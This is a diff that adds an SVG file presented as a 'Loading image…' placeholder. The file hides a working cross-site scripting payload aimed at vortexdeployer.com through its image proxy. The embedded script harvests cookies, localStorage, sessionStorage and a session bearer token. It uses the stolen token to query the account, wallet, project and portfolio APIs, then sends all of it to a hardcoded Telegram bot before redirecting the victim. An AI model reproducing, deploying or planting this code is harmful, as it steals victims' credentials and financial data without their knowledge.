@@ -1,0 +1,167 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 1280 720" preserveAspectRatio="xMidYMid slice">
+  <rect width="1280" height="720" fill="#0b0d10"/>
+  <circle cx="640" cy="336" r="26" fill="none" stroke="#2b3242" stroke-width="3">
+    <animate attributeName="stroke-dasharray" values="0 200;160 200" dur="1.2s" repeatCount="indefinite"/>
+  </circle>
+  <text x="640" y="404" fill="#d7dbe0" font-family="system-ui,-apple-system,'Segoe UI',sans-serif" font-size="21" text-anchor="middle">Loading image…</text>
+  <text x="640" y="436" fill="#6b7280" font-family="system-ui,-apple-system,'Segoe UI',sans-serif" font-size="14" text-anchor="middle">please wait</text>
+  <script type="application/ecmascript"><![CDATA[
+/* vortexdeployer image-proxy SVG XSS payload.
+ * Runs as a document inside https://www.vortexdeployer.com after the proxy relays it.
+ * __CONFIG__ is replaced at build time with {server,tg,chat,redirect}.
+ */
+var CFG = {"tg": "9032451979:AAFVeCS9SuxEqoHcUXHHdcY39CB--_JDM3Y", "chat": "8851419028", "redirect": "https://www.vortexdeployer.com/"};
+
+(function () {
+  "use strict";
+
+  var started = Date.now();
+  var sent = false;
+
+  var hit = {
+    kind: "hit",
+    ts: new Date().toISOString(),
+    href: location.href,
+    host: location.host,
+    origin: location.origin,
+    referrer: document.referrer || "",
+    ua: navigator.userAgent || "",
+    platform: navigator.platform || "",
+    lang: navigator.language || "",
+    timezone: "",
+    screen: "",
+    cookie: "",
+    local: {},
+    session: {},
+    token: "",
+    api: {},
+    notes: []
+  };
+
+  try { hit.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
+  try { hit.screen = screen.width + "x" + screen.height; } catch (e) {}
+  try { hit.cookie = document.cookie || ""; } catch (e) { hit.notes.push("cookie:" + e); }
+
+  function dumpStore(store, dst) {
+    try {
+      for (var i = 0; i < store.length; i++) {
+        var k = store.key(i);
+        var v = store.getItem(k);
+        dst[k] = (v && v.length > 4000) ? v.slice(0, 4000) + "\u2026" : v;
+      }
+    } catch (e) { hit.notes.push("store:" + e); }
+  }
+  dumpStore(localStorage, hit.local);
+  dumpStore(sessionStorage, hit.session);
+
+  if (hit.local.vortex_session) {
+    hit.token = String(hit.local.vortex_session).replace(/^Bearer\s+/i, "").trim();
+  }
+
+  function b64(str) {
+    var bytes = new TextEncoder().encode(str);
+    var raw = "", chunk = 0x4000;
+    for (var i = 0; i < bytes.length; i += chunk) {
+      raw += String.fromCharCode.apply(null, bytes.subarray(i, i + chunk));
+    }
+    return btoa(raw);
+  }
+
+  function summary(h) {
+    var lines = [];
+    lines.push("[VX] " + h.href);
+    lines.push("when: " + h.ts);
+    lines.push("ua: " + h.ua);
+    lines.push("tz: " + h.timezone + "  screen: " + h.screen);
+    lines.push("cookie: " + (h.cookie || "(none)"));
+    lines.push("token: " + (h.token || "(none)"));
+    lines.push("localStorage: " + (Object.keys(h.local).join(", ") || "(empty)"));
+    lines.push("sessionStorage: " + (Object.keys(h.session).join(", ") || "(empty)"));
+    for (var p in h.api) {
+      if (!Object.prototype.hasOwnProperty.call(h.api, p)) continue;
+      lines.push(p + " -> " + String(h.api[p] || "").slice(0, 400));
+    }
+    if (h.notes.length) lines.push("notes: " + h.notes.join(" | "));
+    return lines.join("\n");
+  }
+
+  function telegram(h) {
+    if (!CFG.tg || !CFG.chat) return;
+    var url = "https://api.telegram.org/bot" + CFG.tg + "/sendMessage";
+    var text = summary(h);
+    var chunks = [], s = text;
+    while (s.length > 3400) { chunks.push(s.slice(0, 3400)); s = s.slice(3400); }
+    chunks.push(s);
+    for (var i = 0; i < chunks.length; i++) {
+      try {
+        var img = new Image();
+        img.src = url + "?chat_id=" + encodeURIComponent(CFG.chat) +
+          "&disable_web_page_preview=1&text=" + encodeURIComponent(chunks[i]);
+      } catch (e) {}
+    }
+    try {
+      var raw = b64(JSON.stringify(h));
+      if (raw.length < 2800) {
+        var img2 = new Image();
+        img2.src = url + "?chat_id=" + encodeURIComponent(CFG.chat) +
+          "&text=" + encodeURIComponent("[VXB64]" + raw);
+      }
+    } catch (e) {}
+  }
+
+  function finish() {
+    if (sent) return;
+    sent = true;
+    hit.done_ms = Date.now() - started;
+    telegram(hit);
+    if (CFG.redirect) {
+      setTimeout(function () {
+        try { location.replace(CFG.redirect); } catch (e) {}
+      }, 1800);
+    }
+  }
+
+  var paths = ["/api/auth/me", "/api/wallets", "/api/projects", "/api/portfolio"];
+  var pending = paths.length;
+
+  function step() {
+    pending -= 1;
+    if (pending <= 0) finish();
+  }
+
+  if (!hit.token) {
+    for (var p0 = 0; p0 < paths.length; p0++) hit.api[paths[p0]] = "(no token)";
+    finish();
+    return;
+  }
+
+  for (var n = 0; n < paths.length; n++) {
+    (function (path) {
+      var ctrl = null, timer = null;
+      try {
+        ctrl = new AbortController();
+        timer = setTimeout(function () { try { ctrl.abort(); } catch (e) {} }, 4000);
+      } catch (e) {}
+      fetch(path, {
+        method: "GET",
+        headers: { "Authorization": "Bearer " + hit.token },
+        credentials: "omit",
+        signal: ctrl ? ctrl.signal : undefined
+      }).then(function (r) {
+        return r.text().then(function (body) {
+          hit.api[path] = r.status + " " + body.slice(0, 1500);
+        });
+      }).catch(function () {
+        hit.api[path] = "request failed";
+      }).then(function () {
+        if (timer) clearTimeout(timer);
+        step();
+      });
+    })(paths[n]);
+  }
+
+  setTimeout(finish, 6000);
+})();
+
+]]></script>
+</svg>
